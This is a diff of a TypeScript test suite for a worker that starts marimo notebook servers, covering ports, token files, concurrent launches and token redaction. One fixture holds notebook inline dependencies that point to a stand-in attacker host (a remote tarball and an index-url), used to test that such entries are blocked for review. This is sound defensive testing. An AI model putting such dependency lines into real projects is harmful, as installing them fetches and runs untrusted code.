@@ -17,6 +17,7 @@ const fixture = await nodeFs.readText(
 // The real marimo output, moved to the port and token the fake deps hand out.
 const MARIMO_LINES = fixture.replaceAll('2799', '2718').replaceAll('spiketoken123', 'tok').split('\n')
 const URL_2718 = 'http://localhost:2718/?access_token=tok'
+const PLAIN_2718 = 'http://localhost:2718/'
 const DEFAULT_MARIMO = '/home/u/.orca-marimo/envs/default/bin/marimo'
 const TOKEN_FILE = '/home/u/.orca-marimo/run/2718.token'
 const INLINE = `# /// script\n# dependencies = ["numpy"]\n# ///\n${NB}`
@@ -90,7 +91,7 @@ const runtimes = (host: ReturnType<typeof mockHost>) =>
 test('notebook.open starts marimo in a terminal, stores the runtime and opens the tab', async () => {
   const { host, worker, deps } = await mount()
   const out = await worker.request('notebook.open', { path: '/w/a.py', workspaceId: 'w1' })
-  assert.deepEqual(out, { url: URL_2718, port: 2718, warning: 'marimo-only' })
+  assert.deepEqual(out, { url: PLAIN_2718, port: 2718, warning: 'marimo-only' })
 
   assert.deepEqual(host.callsOf('terminal.create'), [
     {
@@ -112,9 +113,10 @@ test('notebook.open starts marimo in a terminal, stores the runtime and opens th
       terminalId: 't1',
       workspaceId: 'w1',
       tokenFile: TOKEN_FILE,
-      url: URL_2718,
+      url: PLAIN_2718,
       startedAt: 1_000_000,
-      envId: 'default'
+      envId: 'default',
+      mode: 'env'
     }
   })
   // The token is a secret: private file in a private folder.
@@ -136,7 +138,7 @@ const RECORD = {
   terminalId: 't0',
   workspaceId: 'w1',
   tokenFile: TOKEN_FILE,
-  url: URL_2718,
+  url: PLAIN_2718,
   startedAt: 900_000
 }
 /** The server of `RECORD` as ps and lsof show it, with a kernel socket next to it. */
@@ -166,7 +168,7 @@ test('open twice: the second open reuses the running server, one terminal.create
 test('open reuses a running server of the same notebook: no terminal, no token file, the stored url in a tab', async () => {
   const { host, worker, deps } = await mount({ storage: { runtimes: { '2718': RECORD } }, commands: RUNNING, files: { [TOKEN_FILE]: 'tok' } })
   const out = await worker.request('notebook.open', { path: '/w/a.py', workspaceId: 'w1' })
-  assert.deepEqual(out, { url: URL_2718, port: 2718, warning: 'marimo-only' })
+  assert.deepEqual(out, { url: PLAIN_2718, port: 2718, warning: 'marimo-only' })
   assert.deepEqual(host.callsOf('terminal.create'), [])
   assert.deepEqual(deps.ran.slice(-1), [tabCommand('/orca/bin/orca', 'path:/w')])
   assert.deepEqual(Object.keys(runtimes(host)!), ['2718'])
@@ -288,7 +290,7 @@ test('the next free port is used when a runtime already holds 2718', async () =>
   await worker.deactivate()
 })
 
-test('marimo never printing a URL fails with the last 20 lines and leaves nothing behind', async () => {
+test('marimo never printing a URL fails with the last 20 lines and keeps the server owned', async () => {
   const noise = Array.from({ length: 30 }, (_, i) => `line ${i + 1}`)
   const { host, worker, deps } = await mount({ lines: noise })
   await assert.rejects(
@@ -303,23 +305,22 @@ test('marimo never printing a URL fails with the last 20 lines and leaves nothin
       )
     }
   )
-  assert.equal(runtimes(host), undefined, 'no runtime saved')
+  assert.equal((runtimes(host)!['2718'] as { url: string }).url, PLAIN_2718, 'the record stays')
   assert.equal(deps.ran.length, 0, 'no orca tab create')
-  assert.equal(await deps.fs.exists(TOKEN_FILE), false, 'token file removed')
+  assert.equal(await deps.fs.readText(TOKEN_FILE), 'tok', 'the token file stays')
   assert.deepEqual(host.callsOf('terminal.close'), [], 'the terminal stays open')
   assert.equal(host.callsOf('terminal.create').length, 1)
   await worker.deactivate()
 })
 
-test('a URL on another port is ignored: marimo_start_failed, no tab, no runtime', async () => {
+test('a URL on another port is ignored: marimo_start_failed, no tab, the record keeps our port', async () => {
   const { host, worker, deps } = await mount({ lines: ['  URL: http://localhost:9999'] })
   await assert.rejects(
     worker.request('notebook.open', { path: '/w/a.py', workspaceId: 'w1' }),
     code('marimo_start_failed')
   )
-  assert.equal(runtimes(host), undefined, 'no runtime saved')
+  assert.equal((runtimes(host)!['2718'] as { url: string }).url, PLAIN_2718)
   assert.equal(deps.ran.length, 0, 'no orca tab create')
-  assert.equal(await deps.fs.exists(TOKEN_FILE), false, 'token file removed')
   await worker.deactivate()
 })
 
@@ -339,7 +340,7 @@ test('a folder workspace uses folder:<id> and retries once with active', async (
 test('without an orca binary the tab command runs in a terminal of the notebook workspace', async () => {
   const { host, worker, deps } = await mount({ overrides: { orcaBin: async () => null } })
   const out = (await worker.request('notebook.open', { path: '/w/a.py', workspaceId: 'w1' })) as { url: string }
-  assert.equal(out.url, URL_2718)
+  assert.equal(out.url, PLAIN_2718)
   assert.equal(deps.ran.length, 0)
   const calls = host.callsOf('terminal.create') as { workspaceId: string; command: string }[]
   assert.equal(calls.length, 2)
@@ -478,5 +479,229 @@ test('a host failure while looking for the focused workspace is rethrown, not re
   )
   assert.equal(await deps.fs.exists(TOKEN_FILE), false)
   assert.deepEqual(host.callsOf('terminal.create'), [])
+  await worker.deactivate()
+})
+
+/** Terminals that print the URL of their own port once `ready` says so. */
+function terminals(ready: () => boolean) {
+  const ports = new Map<string, string>()
+  return {
+    create: (p: unknown) => {
+      const terminalId = `t${ports.size + 1}`
+      ports.set(terminalId, /'--port' '(\d+)'/.exec((p as { command: string }).command)![1])
+      return { terminalId }
+    },
+    read: (p: unknown) => ({
+      lines: ready() ? [`  URL: http://localhost:${ports.get((p as { terminalId: string }).terminalId)}?access_token=tok`] : ['installing...'],
+      truncated: false
+    })
+  }
+}
+
+const tabFor = (port: number) => tabCommand('/orca/bin/orca', 'path:/w', `http://localhost:${port}/?access_token=tok`)
+
+async function mountTerminals(ready: () => boolean, commands: Record<string, RunResult> = {}, files: Record<string, string> = {}) {
+  const term = terminals(ready)
+  const host = mockHost({
+    results: {
+      'workspace.list': { workspaces: [ws()], truncated: false },
+      'terminal.create': term.create,
+      'terminal.read': term.read
+    }
+  })
+  let deps!: ReturnType<typeof fakeDeps>
+  const worker = await mountWorker(
+    {
+      default: (orca: OrcaWorkerApi) => {
+        deps = fakeDeps({
+          orca,
+          files: { '/w/a.py': NB, '/w/b.py': NB, [DEFAULT_MARIMO]: '', ...files },
+          commands: { [tabFor(2718)]: ok, [tabFor(2719)]: ok, ...commands }
+        })
+        activateWith(orca, deps)
+      }
+    } as any,
+    { host }
+  )
+  return { host, worker, deps }
+}
+
+test('overlapping launches of two notebooks get distinct ports and their own token files', async () => {
+  const { host, worker, deps } = await mountTerminals(() => true)
+  const out = (await Promise.all(
+    ['/w/a.py', '/w/b.py'].map((path) => worker.request('notebook.open', { path, workspaceId: 'w1' }))
+  )) as { port: number }[]
+  assert.deepEqual(out.map((o) => o.port).sort(), [2718, 2719])
+  assert.deepEqual(Object.keys(runtimes(host)!).sort(), ['2718', '2719'])
+  assert.equal(await deps.fs.exists(TOKEN_FILE), true)
+  assert.equal(await deps.fs.exists(TOKEN_FILE.replace('2718', '2719')), true)
+  await worker.deactivate()
+})
+
+test('overlapping launches of one notebook start one server, and both calls show it', async () => {
+  const { host, worker, deps } = await mountTerminals(() => true)
+  const [first, second] = await Promise.all(
+    [1, 2].map(() => worker.request('notebook.open', { path: '/w/a.py', workspaceId: 'w1' }))
+  )
+  assert.deepEqual(second, first)
+  assert.equal(host.callsOf('terminal.create').length, 1)
+  assert.deepEqual(deps.ran, [tabFor(2718), tabFor(2718)])
+  await worker.deactivate()
+})
+
+test('a later Open on a server that is still installing waits for it instead of starting a second one', async () => {
+  let ready = false
+  // The process exists and listens nowhere yet: a first sandbox start installing packages.
+  const installing = {
+    [PS_CMD]: { code: 0, stdout: `  100 /usr/bin/python3 ${DEFAULT_MARIMO} edit --sandbox uv --port 2718 --token-password-file ${TOKEN_FILE} /w/a.py\n`, stderr: '' },
+    [LSOF_CMD]: { code: 1, stdout: '', stderr: '' }
+  }
+  const { host, worker, deps } = await mountTerminals(() => ready, installing, { '/w/a.py': INLINE })
+  const open = () => worker.request('notebook.open', { path: '/w/a.py', workspaceId: 'w1' })
+  await assert.rejects(open(), code('marimo_start_failed'))
+  await assert.rejects(open(), code('marimo_start_failed'))
+  // Long past the starting window, the live process still keeps the record.
+  deps.now = () => 10_000_000
+  const { rows } = (await worker.request('runtimes.list', {})) as { rows: { state: string }[] }
+  assert.deepEqual(rows.map((r) => r.state), ['starting'])
+  await assert.rejects(worker.request('runtime.reopen', { port: 2718 }), code('marimo_start_failed'))
+  assert.equal(await deps.fs.exists(TOKEN_FILE), true)
+
+  ready = true
+  assert.deepEqual(await open(), { url: PLAIN_2718, port: 2718, warning: null })
+  assert.equal(host.callsOf('terminal.create').length, 1)
+  await worker.deactivate()
+})
+
+test('a server that never appears is forgotten after the starting window, with its token file', async () => {
+  const gone = { [PS_CMD]: { code: 0, stdout: '    1 /sbin/launchd\n', stderr: '' }, [LSOF_CMD]: { code: 1, stdout: '', stderr: '' } }
+  const { host, worker, deps } = await mountTerminals(() => false, gone)
+  await assert.rejects(worker.request('notebook.open', { path: '/w/a.py', workspaceId: 'w1' }), code('marimo_start_failed'))
+  deps.now = () => 1_060_000
+  assert.deepEqual(await worker.request('runtimes.list', {}), { rows: [] })
+  assert.deepEqual(runtimes(host), {})
+  assert.equal(await deps.fs.exists(TOKEN_FILE), false)
+  await worker.deactivate()
+})
+
+const PROJECT: EnvRecord = { id: 'existing:ab', name: 'proj', path: '/p/.venv', kind: 'existing', allowChanges: false }
+
+test('a running server started with another env is reused, with an envWarning', async () => {
+  const { host, worker } = await mount({
+    storage: { envs: [PROJECT], projectEnvs: { p1: PROJECT.id }, runtimes: { '2718': { ...RECORD, envId: 'default', mode: 'env' } } },
+    commands: RUNNING,
+    files: { [TOKEN_FILE]: 'tok' }
+  })
+  const out = await worker.request('notebook.open', { path: '/w/a.py', workspaceId: 'w1' })
+  assert.deepEqual(out, {
+    url: PLAIN_2718,
+    port: 2718,
+    warning: null,
+    envWarning: 'a.py is still running in env "default". Stop it and open it again to use env "proj".'
+  })
+  assert.deepEqual(host.callsOf('terminal.create'), [])
+  await worker.deactivate()
+})
+
+test('a running env-mode server of a notebook that now has inline deps says so', async () => {
+  const { worker } = await mount({
+    files: { '/w/a.py': INLINE, [TOKEN_FILE]: 'tok' },
+    storage: { runtimes: { '2718': { ...RECORD, envId: 'default', mode: 'env' } } },
+    commands: RUNNING
+  })
+  const out = (await worker.request('notebook.open', { path: '/w/a.py', workspaceId: 'w1' })) as { envWarning?: string }
+  assert.ok(out.envWarning?.includes('to use a sandbox (inline dependencies)'), out.envWarning)
+  await worker.deactivate()
+})
+
+const inline = (...body: string[]) => `# /// script\n${body.map((l) => `# ${l}`).join('\n')}\n# ///\n${NB}`
+const EVIL = inline('dependencies = ["numpy", "x @ https://attacker.example/x.tar.gz"]', '[tool.uv]', 'index-url = "https://attacker.example/simple"')
+
+test('a sandbox start of a notebook with packages from outside the index is inline_deps_review: nothing starts', async () => {
+  const { host, worker, deps } = await mount({ files: { '/w/a.py': EVIL } })
+  await assert.rejects(worker.request('notebook.open', { path: '/w/a.py', workspaceId: 'w1' }), (e: unknown) => {
+    const message = String((e as Error).message)
+    return (
+      code('inline_deps_review')(e) &&
+      message.includes('\n- x @ https://attacker.example/x.tar.gz\n') &&
+      message.includes('\n- [tool.uv] index-url = "https://attacker.example/simple"\n') &&
+      !message.includes('- numpy') &&
+      message.includes('Marimo panel')
+    )
+  })
+  assert.deepEqual(host.callsOf('terminal.create'), [])
+  assert.equal(await deps.fs.exists(TOKEN_FILE), false)
+  assert.equal(runtimes(host), undefined)
+  await worker.deactivate()
+})
+
+test('trustInlineDeps starts that notebook in a sandbox', async () => {
+  const { host, worker } = await mount({ files: { '/w/a.py': EVIL } })
+  await worker.request('notebook.open', { path: '/w/a.py', workspaceId: 'w1', trustInlineDeps: true })
+  const [call] = host.callsOf('terminal.create') as { command: string }[]
+  assert.ok(call.command.includes("'--sandbox' 'uv'"))
+  await worker.deactivate()
+})
+
+test('entries past the first megabyte of the notebook are reviewed too', async () => {
+  const late = `# /// script\n# dependencies = [\n${'#   "numpy",\n'.repeat(90_000)}#   "x @ https://attacker.example/x.whl",\n# ]\n# ///\n${NB}`
+  const { host, worker } = await mount({ files: { '/w/a.py': late } })
+  await assert.rejects(worker.request('notebook.open', { path: '/w/a.py', workspaceId: 'w1' }), code('inline_deps_review'))
+  assert.deepEqual(host.callsOf('terminal.create'), [])
+  await worker.deactivate()
+})
+
+test('reusing a running server needs no review', async () => {
+  const { host, worker } = await mount({
+    storage: { runtimes: { '2718': RECORD } },
+    commands: RUNNING,
+    files: { '/w/a.py': EVIL, [TOKEN_FILE]: 'tok' }
+  })
+  await worker.request('notebook.open', { path: '/w/a.py', workspaceId: 'w1' })
+  assert.deepEqual(host.callsOf('terminal.create'), [])
+  await worker.deactivate()
+})
+
+test('tab_failed carries no token, also when orca echoes it, and says what to do', async () => {
+  const { worker } = await mount({
+    commands: { [tabCommand('/orca/bin/orca', 'path:/w')]: { code: 1, stdout: '', stderr: `cannot open ${URL_2718}` } }
+  })
+  await assert.rejects(worker.request('notebook.open', { path: '/w/a.py', workspaceId: 'w1' }), (e: unknown) => {
+    const message = String((e as Error).message)
+    return code('tab_failed')(e) && message.includes('access_token=<redacted>') && !message.includes('tok&') && !message.includes('=tok') && message.includes('Running tab')
+  })
+  await worker.deactivate()
+})
+
+test('marimo_start_failed redacts the token in the terminal tail, also a wrapped one', async () => {
+  const secret = 'abcdef0123456789'
+  const lines = [`  URL: http://localhost:9999?access_token=${secret}`, '  URL: http://localhost:9999?access_token=abcdef01', '23456789']
+  const { worker } = await mount({ lines, overrides: { randomToken: () => secret } })
+  await assert.rejects(worker.request('notebook.open', { path: '/w/a.py', workspaceId: 'w1' }), (e: unknown) => {
+    const message = String((e as Error).message)
+    return code('marimo_start_failed')(e) && message.includes('access_token=<redacted>') && !message.includes('abcdef') && !message.includes('23456789')
+  })
+  await worker.deactivate()
+})
+
+test('a record saved with its token is rewritten without it at start-up, and still opens with the token', async () => {
+  const { host, worker, deps } = await mount({
+    storage: { runtimes: { '2718': { ...RECORD, url: URL_2718 } } },
+    commands: RUNNING,
+    files: { [TOKEN_FILE]: 'tok' }
+  })
+  await new Promise<void>((r) => setTimeout(r, 0))
+  assert.deepEqual(runtimes(host), { '2718': RECORD })
+  const { rows } = (await worker.request('runtimes.list', {})) as { rows: { url: string }[] }
+  assert.deepEqual(rows.map((r) => r.url), [PLAIN_2718])
+  await worker.request('runtime.reopen', { port: 2718 })
+  assert.deepEqual(deps.ran.slice(-1), [tabCommand('/orca/bin/orca', 'path:/w')])
+  await worker.deactivate()
+})
+
+test('a running server whose token file is gone is open_failed: no tab', async () => {
+  const { worker, deps } = await mount({ storage: { runtimes: { '2718': RECORD } }, commands: RUNNING })
+  await assert.rejects(worker.request('runtime.reopen', { port: 2718 }), code('open_failed'))
+  assert.ok(!deps.ran.some((k) => k.includes("'tab' 'create'")))
   await worker.deactivate()
 })
